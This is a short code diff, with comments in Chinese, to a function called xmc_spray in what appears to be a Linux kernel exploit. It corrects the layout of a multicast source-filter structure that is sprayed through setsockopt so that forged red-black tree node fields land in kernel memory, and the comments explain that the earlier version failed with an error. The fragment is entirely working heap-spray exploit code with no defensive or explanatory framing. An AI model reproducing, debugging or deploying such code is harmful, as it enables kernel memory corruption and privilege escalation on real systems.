@@ -1586,8 +1586,13 @@ static void xmc_spray(uint64_t X, uint64_t lk)   /* ★A432: 用 MCAST 264B 先�
     mr.imr_multiaddr.s_addr = htonl(0xef000001UL);
     mr.imr_interface.s_addr = htonl(0x7f000001UL);
     memset(b, 0, sizeof b);
-    *(uint16_t *)(b + 0x08) = AF_INET;                 /* gsr_group family */
-    *(uint16_t *)(b + 0x88) = AF_INET;                 /* gsr_source family（随后被 pselect 覆盖） */
+    /* ★A435: opt=46 是 MCAST_MSFILTER ⇒ struct group_filter：
+     *   gf_group.family@0x08 / gf_fmode@0x88 / gf_numsrc@0x8c / gf_slist[0].family@0x90
+     *   0x88 是 gf_fmode（不是 family！之前写 2 会让 setsockopt 直接 -EINVAL，X 从未落地）
+     *   gf_numsrc=0 ⇒ 不需要 slist ⇒ 也不用碰 0x90 */
+    *(uint16_t *)(b + 0x08) = AF_INET;                 /* gf_group.ss_family */
+    *(uint32_t *)(b + 0x88) = 0;                       /* gf_fmode = MCAST_INCLUDE */
+    *(uint32_t *)(b + 0x8c) = 0;                       /* gf_numsrc = 0 */
     *(uint64_t *)(b + 0x30 + 0x00) = 0;                /* X.tree.pc */
     *(uint64_t *)(b + 0x30 + 0x08) = 0;                /* X.rb_right */
     *(uint64_t *)(b + 0x30 + 0x10) = 0;                /* X.rb_left */
